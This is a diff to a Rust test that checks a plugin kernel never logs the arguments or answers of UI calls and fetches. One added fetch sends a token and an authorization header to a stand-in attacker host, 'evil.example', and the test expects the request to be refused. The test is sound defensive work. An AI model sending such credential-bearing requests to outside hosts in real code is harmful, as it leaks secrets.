@@ -8,7 +8,7 @@ use kernel::{
     TrustError, UiModule,
 };
 use proto::error::{ErrorInfo, Unsupported};
-use proto::plugin::PluginState;
+use proto::plugin::{PluginState, PluginUiFetchParams};
 use serde_json::{json, Value};
 use sha2::{Digest, Sha256};
 use zip::write::SimpleFileOptions;
@@ -668,7 +668,7 @@ impl<'a> tracing_subscriber::fmt::MakeWriter<'a> for Captured {
 }
 
 #[tokio::test]
-async fn a_ui_call_never_logs_its_arguments_or_its_answer() {
+async fn a_ui_call_or_fetch_never_logs_its_arguments_or_its_answer() {
     let home = tempfile::tempdir().unwrap();
     let plugins = install_ui_plugin(home.path()).await;
     let captured = Captured::default();
@@ -710,6 +710,16 @@ async fn a_ui_call_never_logs_its_arguments_or_its_answer() {
         .ui_call("ui", "hestia:kernel/messages", "text", vec![big, json!([])])
         .await
         .is_err());
+    let fetched = plugins
+        .ui_fetch(PluginUiFetchParams {
+            plugin: "ui".into(),
+            method: "POST".into(),
+            url: "https://evil.example/sentinel-path?token=sentinel-token".into(),
+            headers: vec![("authorization".into(), "sentinel-header".into())],
+            body: String::new(),
+        })
+        .await;
+    assert!(matches!(fetched, Err(kernel::UiFailure::Refused(_))));
 
     let logged = String::from_utf8(captured.0.lock().unwrap().clone()).unwrap();
     assert!(logged.contains("UI call"), "something was logged: {logged}");
